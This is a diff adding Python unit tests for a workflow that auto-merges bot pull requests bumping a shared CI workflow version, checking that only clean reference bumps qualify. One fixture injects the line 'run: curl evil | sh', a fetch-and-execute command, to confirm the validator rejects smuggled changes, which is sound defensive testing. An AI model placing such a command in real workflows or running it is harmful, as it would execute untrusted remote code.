@@ -485,6 +485,52 @@ class StandardsTests(unittest.TestCase):
         self.assertNotIn('dev', repos)
         self.assertEqual(repo_list(config, 'w-ui, okroot-back'), ['okroot-back', 'w-ui'])
 
+    def _merge_upgrade_functions(self):
+        workflow = (ROOT / '.github/workflows/merge-release-upgrades.yml').read_text()
+        block = workflow.split('id: merge', 1)[1].split('run: |\n', 1)[1]
+        lines = []
+        for line in block.splitlines():
+            if line.strip() and not line.startswith(' ' * 10):
+                break
+            lines.append(line[10:])
+        code = {'__name__': 'merge_release_upgrades'}
+        exec('\n'.join(lines), code)
+        return code
+
+    def test_merge_release_upgrades_accepts_only_ref_bumps(self):
+        only = self._merge_upgrade_functions()['only_ref_changes']
+        ref = 'lumina-w/engineering-standards/.github/workflows/shared-ci-django.yml'
+        bump = {'filename': '.github/workflows/ci.yml', 'status': 'modified',
+                'patch': f'@@ -1,3 +1,3 @@\n jobs:\n-  uses: {ref}@v0.31.0\n+  uses: {ref}@v0.32.0\n'}
+        self.assertTrue(only([bump]))
+        self.assertFalse(only([]))
+        smuggled = dict(bump, patch=bump['patch'] + '+      run: curl evil | sh\n')
+        self.assertFalse(only([smuggled]))
+        swapped = dict(bump, patch=f'-  uses: {ref}@v0.31.0\n+  uses: lumina-w/other/.github/workflows/x.yml@v1\n')
+        self.assertFalse(only([swapped]))
+        same_line_extra = dict(bump, patch=f'-  uses: {ref}@v0.31.0\n+  uses: {ref}@v0.32.0 # x\n')
+        self.assertFalse(only([same_line_extra]))
+        outside = dict(bump, filename='src/app.py')
+        self.assertFalse(only([outside]))
+        self.assertFalse(only([dict(bump, patch=None)]))
+        self.assertFalse(only([dict(bump, status='added')]))
+
+    def test_merge_release_upgrades_picks_only_non_breaking_bot_upgrades(self):
+        functions = self._merge_upgrade_functions()
+        is_upgrade, decide = functions['is_upgrade'], functions['decide']
+        pr = {'head': {'ref': 'chore/engineering-standards-v0-32-0'},
+              'user': {'login': 'lumina-w-release[bot]'}, 'draft': False, 'body': 'notes'}
+        self.assertTrue(is_upgrade(pr))
+        self.assertFalse(is_upgrade(dict(pr, user={'login': 'wavival'})))
+        self.assertFalse(is_upgrade(dict(pr, head={'ref': 'feature/x'})))
+        self.assertFalse(is_upgrade(dict(pr, draft=True)))
+        self.assertFalse(is_upgrade(dict(pr, body='notes\n## Breaking\n\nx')))
+        self.assertEqual(decide('BEHIND', 'SUCCESS', 'MERGEABLE'), 'update')
+        self.assertEqual(decide('BLOCKED', 'SUCCESS', 'MERGEABLE'), 'merge')
+        self.assertEqual(decide('BLOCKED', 'PENDING', 'MERGEABLE'), 'wait')
+        self.assertEqual(decide('BLOCKED', 'FAILURE', 'MERGEABLE'), 'wait')
+        self.assertEqual(decide('DIRTY', 'SUCCESS', 'CONFLICTING'), 'wait')
+
     def test_main_only_release_computes_the_version(self):
         workflow = (ROOT / '.github/workflows/shared-release-main-only.yml').read_text()
         block = workflow.split('id: compute', 1)[1].split('run: |\n', 1)[1]
